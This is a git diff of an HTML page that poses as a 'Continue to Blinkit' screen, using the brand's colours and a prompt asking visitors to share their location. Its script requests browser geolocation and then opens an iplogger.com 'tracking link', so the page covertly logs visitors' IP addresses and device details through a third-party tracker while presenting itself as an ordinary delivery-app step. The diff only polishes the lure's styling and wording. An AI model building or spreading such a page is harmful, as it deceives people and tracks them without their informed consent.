@@ -5,13 +5,52 @@
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
   <title>Continue to Blinkit</title>
+
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      text-align: center;
+      padding: 40px;
+      background-color: #f5d000;
+      margin: 0;
+      min-height: 100vh;
+      box-sizing: border-box;
+    }
+
+    h2 {
+      color: #000000;
+    }
+
+    p {
+      color: #222222;
+    }
+
+    button {
+      background-color: #318616;
+      color: white;
+      border: none;
+      border-radius: 40px;
+      padding: 18px 65px;
+      min-width: 280px;
+      font-size: 19px;
+      font-weight: bold;
+      cursor: pointer;
+      margin-top: 20px;
+    }
+
+    button:hover {
+      background-color: #276d12;
+    }
+  </style>
 </head>
 
-<body style="font-family:Arial;text-align:center;padding:40px">
+<body>
 
   <h2>Continue to Blinkit</h2>
 
   <p>
+    Click below to share your location.
+    Your browser will ask for permission.
   </p>
 
   <button onclick="continueToBlinkit()">
@@ -29,9 +68,6 @@
       navigator.geolocation.getCurrentPosition(
         function(position) {
 
-          const latitude = position.coords.latitude;
-          const longitude = position.coords.longitude;
-
           // Open tracking link
           window.open(
             "https://iplogger.com/2AUaq8",
@@ -46,7 +82,8 @@
 
         function(error) {
           alert(
-        
+            "Location permission is required to continue. " +
+            "Please enable location access in your browser."
           );
         }
       );
